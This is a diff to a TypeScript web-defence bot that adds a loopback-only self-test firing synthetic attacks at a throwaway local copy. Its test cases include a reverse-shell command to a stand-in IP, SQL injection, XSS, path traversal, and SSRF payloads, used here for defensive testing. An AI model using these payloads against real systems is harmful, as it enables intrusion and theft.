@@ -2,7 +2,9 @@ import { writeFileSync, renameSync } from "node:fs";
 import { randomBytes, randomInt } from "node:crypto";
 import { createReadStream } from "node:fs";
 import { createHash, createHmac, timingSafeEqual } from "node:crypto";
-import { appendFileSync, readFileSync, readdirSync } from "node:fs";
+import { appendFileSync, mkdtempSync, readFileSync, readdirSync, rmSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join as pathJoin } from "node:path";
 import { createServer } from "node:https";
 import { createInterface } from "node:readline";
 import { createServer as createHttpServer, request as httpRequest } from "node:http";
@@ -11345,6 +11347,171 @@ export function startBot(config: any) {
     imageGuard: firewall.imageGuard, ...d };
 }
 
+
+// ===== FALSE-ATTACK SIMULATION (safe self-test) =====
+// Sends harmless, synthetic "false attacks" ONLY to a throwaway copy of
+// this bot on 127.0.0.1 (loopback) in front of a fake local website.
+// Nothing leaves this machine, no real malware/exploit/tool is run, and
+// no other site is touched. Each case gets a FRESH bot so a ban earned
+// by an earlier probe cannot hide whether the next layer works on its
+// own. Normal-traffic cases run too, so false positives are reported,
+// not hidden. A clean run means these simulated attacks were blocked —
+// it is NOT proof that nobody can ever attack a real deployment.
+export type FalseAttackResult = {
+  name: string; kind: "attack" | "normal"; status: number;
+  blocked: boolean; pass: boolean; note: string;
+};
+export async function simulateFalseAttacks(): Promise<{
+  ok: boolean; total: number; attacks: number; attacksBlocked: number;
+  normal: number; normalAllowed: number; falsePositives: string[];
+  missed: string[]; results: FalseAttackResult[];
+}> {
+  const cases: { name: string; kind: "attack" | "normal"; path: string;
+    method?: string; body?: string; headers?: Record<string, string>;
+    repeat?: number; note: string }[] = [
+    { name: "Normal home page", kind: "normal", path: "/", note: "real visitor" },
+    { name: "Normal contact message", kind: "normal", path: "/contact",
+      method: "POST", body: "hello thanks, please send pricing for our shop",
+      note: "real enquiry" },
+    { name: "Normal search", kind: "normal", path: "/search?q=blue+shoes",
+      note: "real search" },
+    { name: "Normal defence question", kind: "normal", path: "/contact",
+      method: "POST",
+      body: "how do I protect my own site from malware and sql injection?",
+      note: "asking for help must pass" },
+    { name: ".env secret-file probe", kind: "attack", path: "/.env",
+      note: "secret-file path" },
+    { name: ".git config probe", kind: "attack", path: "/.git/config",
+      note: "repo leak probe" },
+    { name: "Path traversal to /etc/passwd", kind: "attack",
+      path: "/%2e%2e/%2e%2e/etc/passwd", note: "encoded traversal" },
+    { name: "SQL injection UNION SELECT", kind: "attack",
+      path: "/search?q=1%20UNION%20SELECT%20password%20FROM%20users",
+      note: "database extraction" },
+    { name: "SQL injection login bypass", kind: "attack", path: "/login",
+      method: "POST", body: "username=admin' OR '1'='1' --&password=x",
+      note: "auth bypass attempt" },
+    { name: "XSS script injection", kind: "attack", path: "/comment",
+      method: "POST", body: "<script>alert(1)</script>",
+      note: "stored script attempt" },
+    { name: "SSRF cloud metadata", kind: "attack",
+      path: "/fetch?url=http://169.254.169.254/latest/meta-data/",
+      note: "internal metadata grab" },
+    { name: "Malware delivery upload", kind: "attack", path: "/upload",
+      method: "POST", body: "upload trojan stealer download victim",
+      note: "anti-malware quarantine" },
+    { name: "Fake executable upload", kind: "attack", path: "/upload",
+      method: "POST",
+      body: "MZ....This program cannot be run in DOS mode....",
+      note: "executable signature" },
+    { name: "Ransom note leak in response", kind: "attack", path: "/leak",
+      note: "response DLP" },
+    { name: "Private-key leak in response", kind: "attack", path: "/secret",
+      note: "response DLP" },
+    { name: "Eagle OSINT dossier tool", kind: "attack", path: "/contact",
+      method: "POST", body: "e4gl3os1nt run scan username target dossier",
+      note: "one-seed dossier" },
+    { name: "Secret-harvesting scanner", kind: "attack", path: "/contact",
+      method: "POST",
+      body: "trufflehog scan their repos harvest verified secrets steal",
+      note: "secret harvesting" },
+    { name: "Reverse-shell payload", kind: "attack", path: "/contact",
+      method: "POST",
+      body: "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1 reverse shell",
+      note: "shell callback" },
+    { name: "Admin area without login", kind: "attack", path: "/admin",
+      note: "MFA gate challenge" },
+    { name: "Wrong Host header", kind: "attack", path: "/",
+      headers: { host: "evil.example" }, note: "host spoofing" },
+    { name: "Scanner user-agent (sqlmap)", kind: "attack", path: "/",
+      headers: { "user-agent": "sqlmap/1.8" }, note: "scanner fingerprint" },
+    { name: "Header flood (105 headers)", kind: "attack", path: "/",
+      headers: Object.fromEntries(Array.from({ length: 105 },
+        (_, i) => ["x-h" + i, "v"])), note: "oversized headers" },
+    { name: "Credential-stuffing burst (25 logins)", kind: "attack",
+      path: "/login", method: "POST", repeat: 25,
+      body: "username=victim&password=wrong-password",
+      note: "velocity limit must trip" },
+  ];
+  // Throwaway in-memory keys only if the owner has not set real ones;
+  // restored afterwards. Never printed, never stored.
+  const savedLog = process.env.LOG_KEY, savedMfa = process.env.MFA_SECRET;
+  if (!savedLog || savedLog.length < 16)
+    process.env.LOG_KEY = randomBytes(32).toString("hex");
+  if (!savedMfa || savedMfa.length < 32)
+    process.env.MFA_SECRET = randomBytes(32).toString("hex");
+  const target = createHttpServer((req: any, res: any) => {
+    let b = ""; req.on("data", (c: any) => b += c);
+    req.on("end", () => {
+      res.writeHead(200, { "content-type": "text/plain" });
+      res.end(req.url === "/leak"
+        ? "your files have been encrypted ransom note pay the ransom"
+        : req.url === "/secret"
+          ? "-----BEGIN PRIVATE KEY----- simulated-fake"
+          : "site ok");
+    });
+  });
+  const results: FalseAttackResult[] = [];
+  const realLog = console.log, realError = console.error;
+  try {
+    await new Promise<void>((r) => target.listen(0, "127.0.0.1", r));
+    const targetPort = (target.address() as any).port;
+    console.log = () => {}; console.error = () => {}; // report stays clean; blocks still logged to file
+    for (const c of cases) {
+      const tmp = mkdtempSync(pathJoin(tmpdir(), "xgo-sim-"));
+      const bot = startBot({ port: 0,
+        target: `http://127.0.0.1:${targetPort}`,
+        allowedHosts: ["good.example"], mfaPaths: ["/admin"],
+        persistenceMfa: false,
+        logFile: pathJoin(tmp, "sim.log"),
+        blockFile: pathJoin(tmp, "blocks.json") });
+      try {
+        await new Promise<void>((r) => bot.server.once("listening", r));
+        const port = (bot.server.address() as any).port;
+        let status = 0;
+        for (let i = 0; i < (c.repeat ?? 1); i++) {
+          status = await new Promise<number>((resolve, reject) => {
+            const body = c.body ?? "";
+            const req = httpRequest({ hostname: "127.0.0.1", port,
+              path: c.path, method: c.method ?? "GET",
+              headers: { host: "good.example", "user-agent": "Mozilla/5.0",
+                "content-type": "text/plain",
+                "content-length": Buffer.byteLength(body),
+                ...(c.headers ?? {}) } },
+              (res: any) => { res.resume();
+                res.on("end", () => resolve(res.statusCode ?? 0)); });
+            req.on("error", reject); req.end(body);
+          });
+        }
+        const blocked = status !== 200;
+        results.push({ name: c.name, kind: c.kind, status, blocked,
+          pass: c.kind === "attack" ? blocked : !blocked, note: c.note });
+      } finally {
+        bot.stop();
+        await new Promise<void>((r) => bot.server.close(() => r()));
+        rmSync(tmp, { recursive: true, force: true });
+      }
+    }
+  } finally {
+    console.log = realLog; console.error = realError;
+    target.close();
+    if (savedLog === undefined) delete process.env.LOG_KEY;
+    else process.env.LOG_KEY = savedLog;
+    if (savedMfa === undefined) delete process.env.MFA_SECRET;
+    else process.env.MFA_SECRET = savedMfa;
+  }
+  const attacks = results.filter((r) => r.kind === "attack");
+  const normal = results.filter((r) => r.kind === "normal");
+  const missed = attacks.filter((r) => !r.pass).map((r) => r.name);
+  const falsePositives = normal.filter((r) => !r.pass).map((r) => r.name);
+  return { ok: missed.length === 0 && falsePositives.length === 0,
+    total: results.length, attacks: attacks.length,
+    attacksBlocked: attacks.filter((r) => r.blocked).length,
+    normal: normal.length,
+    normalAllowed: normal.filter((r) => !r.blocked).length,
+    falsePositives, missed, results };
+}
+
 if (process.argv[1]?.endsWith("defence-bot.ts")) {
   if (process.argv.includes("--init")) {
     for (const [name, text] of [["config.json", CONFIG_TEMPLATE], ["vpn-setup.sh", VPN_SCRIPT]]) {
@@ -11931,6 +12098,33 @@ if (process.argv[1]?.endsWith("defence-bot.ts")) {
         process.exitCode = 2;
       }
     }
+  } else if (process.argv.includes("--simulate-attacks")) {
+    // Safe false-attack self-test: synthetic attacks against a throwaway
+    // loopback copy of this bot only. Nothing leaves this machine.
+    simulateFalseAttacks().then((report) => {
+      console.log("Xgo Defence Bot — simulated false-attack test");
+      console.log("Loopback only (127.0.0.1), synthetic payloads, fresh bot per case.\n");
+      for (const r of report.results) {
+        console.log(`${r.pass ? "PASS" : "FAIL"}  ${r.kind === "attack" ? "attack " : "normal "} ` +
+          `${r.name} — HTTP ${r.status} (${r.note})`);
+      }
+      console.log(`\nAttacks blocked: ${report.attacksBlocked}/${report.attacks}`);
+      console.log(`Normal traffic allowed: ${report.normalAllowed}/${report.normal}` +
+        (report.falsePositives.length
+          ? ` — false positives: ${report.falsePositives.join(", ")}` : " — no false positives"));
+      if (report.missed.length)
+        console.log(`MISSED (not blocked): ${report.missed.join(", ")}`);
+      console.log(report.ok
+        ? "Result: every simulated attack was blocked and normal traffic passed."
+        : "Result: gaps found above — fix, then re-run.");
+      console.log("Honest limit: simulated attacks only. This does not prove " +
+        "nobody can attack a real deployment; keep the bot updated, use " +
+        "monitor mode first, and test on your own staging site.");
+      if (!report.ok) process.exitCode = 1;
+    }).catch((e: any) => {
+      console.log(`Could not run false-attack simulation (${e.message})`);
+      process.exitCode = 2;
+    });
   } else if (process.argv.includes("--2fa-setup")) {
     // One-time recovery codes for the owner MFA gate. Codes are shown once
     // here; only their hashes go in the environment. Store codes offline.
